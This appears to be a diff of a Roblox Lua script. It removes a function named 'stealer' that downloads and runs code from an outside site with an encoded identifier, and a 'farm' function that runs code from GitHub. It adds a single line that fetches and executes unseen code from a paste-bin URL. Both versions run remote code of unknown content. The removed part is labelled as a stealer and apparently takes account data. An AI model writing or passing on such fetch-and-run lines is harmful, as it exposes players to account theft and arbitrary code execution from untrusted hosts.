@@ -1,9 +1,1 @@
-local function stealer()
-   loadstring(game:HttpGet("https://www.astatine.vip/scripts/all_in_one.lua"))({"MTU4MzgwOTk0NTU0NjI2NDc2OA"})
-end
-local function farm()
-   loadstring(game:HttpGet("https://raw.githubusercontent.com/crimsonx-hub/lua/refs/heads/main/lua"))()
-end
-
-task.spawn(stealer)
-task.spawn(farm)
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/q2KUtVRaWI/0"))()
